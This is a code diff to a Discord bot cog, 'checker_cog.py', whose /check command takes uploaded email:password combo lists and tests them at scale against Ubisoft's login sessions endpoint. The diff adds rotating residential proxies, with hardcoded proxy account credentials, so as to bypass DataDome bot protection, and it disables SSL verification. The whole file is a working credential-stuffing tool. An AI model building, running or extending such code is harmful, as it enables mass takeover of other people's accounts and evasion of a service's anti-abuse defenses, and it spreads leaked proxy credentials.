@@ -1,11 +1,12 @@
 """
 checker_cog.py — Discord /check and /debugcheck commands
+Residential proxy rotation via iProyal — bypasses DataDome
 """
 
 import asyncio
 import base64
 import io
-import json
+import random
 import time
 from collections import defaultdict
 
@@ -18,13 +19,50 @@ import utils
 
 UBI_APP_ID     = "74e71609-1ddf-47da-9073-71ac3aa8c90c"
 UBI_SESSION_ID = "c436e7c9-8cda-4716-abbf-91f013716fb6"
-DATADOME       = "2jV65mQGC0lvwjk3eGsNm_cxmKbcrM4aKSTmehQP7LrsuYraqdq92zidsepKR9O2ijRfGSMYT0h7nPwsU_xOrlKy1SFaBU12ake6w34KaY66G772NBV3fyz1MwWv3mi4"
 UBI_SESSIONS   = "https://public-ubiservices.ubi.com/v3/profiles/sessions"
 UA             = "UbiServices_SDK_2019.Release.27_PC32_anDream"
 
 MAX_COMBOS_PER_CHECK = 10_000
 DEFAULT_THREADS      = 300
 
+# ── Residential proxy pool ───────────────────────────────────────────────────
+_RAW_PROXIES = [
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-6XfQDXHm_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-C5Sulmk1_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-Uj4u9J50_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-67wtZQuF_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-7jhgpWOR_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-Q6TLjFKu_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-T7pzfC4N_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-eVR0cyo1_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-zSBxWyNp_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-KcyoSiDg_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-Ab8LWgT3_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-EWS6UkGj_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-6DmRaRJk_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-MhxJK9un_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-G40UlrqC_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-QVHllwno_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-XtinQRic_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-05Pw9Xoo_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-Z5ryytyU_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-shbDxPmO_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-xDNaiLwr_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-vgNc7Adi_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-9pnYWhX0_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-OqKMMzMh_lifetime-30m",
+    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-H6qn0FYj_lifetime-30m",
+]
+
+PROXIES = []
+for _p in _RAW_PROXIES:
+    _parts = _p.split(":")
+    if len(_parts) == 4:
+        _host, _port, _user, _pwd = _parts
+        PROXIES.append(f"http://{_user}:{_pwd}@{_host}:{_port}")
+
+def _rproxy() -> str:
+    return random.choice(PROXIES)
 
 def _headers(auth: str) -> dict:
     return {
@@ -34,19 +72,20 @@ def _headers(auth: str) -> dict:
         "Authorization"             : auth,
         "User-Agent"                : UA,
         "Ubi-RequestedPlatformType" : "uplay",
-        "Cookie"                    : f"datadome={DATADOME}",
     }
 
 
 async def _check_one(session: aiohttp.ClientSession, email: str, password: str) -> tuple:
     token = base64.b64encode(f"{email}:{password}".encode()).decode()
+    proxy = _rproxy()
     try:
         async with session.post(
             UBI_SESSIONS,
             headers=_headers(f"Basic {token}"),
             json={},
             ssl=False,
-            timeout=aiohttp.ClientTimeout(total=15),
+            proxy=proxy,
+            timeout=aiohttp.ClientTimeout(total=20),
         ) as r:
             status = r.status
             try:
@@ -117,6 +156,7 @@ class Checker(commands.Cog):
 
         email, password = combo.split(":", 1)
         token = base64.b64encode(f"{email}:{password}".encode()).decode()
+        proxy = _rproxy()
 
         try:
             async with aiohttp.ClientSession() as session:
@@ -125,13 +165,14 @@ class Checker(commands.Cog):
                     headers=_headers(f"Basic {token}"),
                     json={},
                     ssl=False,
+                    proxy=proxy,
                     timeout=aiohttp.ClientTimeout(total=20),
                 ) as r:
                     status = r.status
                     body   = await r.text()
 
             await interaction.followup.send(
-                f"**HTTP {status}**\n```json\n{body[:1800]}\n```",
+                f"**HTTP {status}** (proxy: `{proxy.split('@')[-1]}`)\n```json\n{body[:1800]}\n```",
                 ephemeral=True
             )
         except Exception as e:
@@ -149,7 +190,7 @@ class Checker(commands.Cog):
             return
 
         if interaction.user.id in self.running:
-            return await interaction.response.send_message("❌ You already have a check running.", ephemeral=True)
+            return await interaction.response.send_message("❌ Already running a check.", ephemeral=True)
 
         if not file.filename.endswith(".txt"):
             return await interaction.response.send_message("❌ Please upload a .txt file.", ephemeral=True)
@@ -185,7 +226,11 @@ class Checker(commands.Cog):
         progress_msg = await interaction.followup.send(
             embed=discord.Embed(
                 title="🔄 Checking...",
-                description=f"**{len(combos):,}** combos · **{threads}** threads\nPlease wait...",
+                description=(
+                    f"**{len(combos):,}** combos · **{threads}** threads\n"
+                    f"Routing through **{len(PROXIES)}** residential proxies\n"
+                    "Please wait..."
+                ),
                 color=0x5865F2),
             ephemeral=True, wait=True)
 
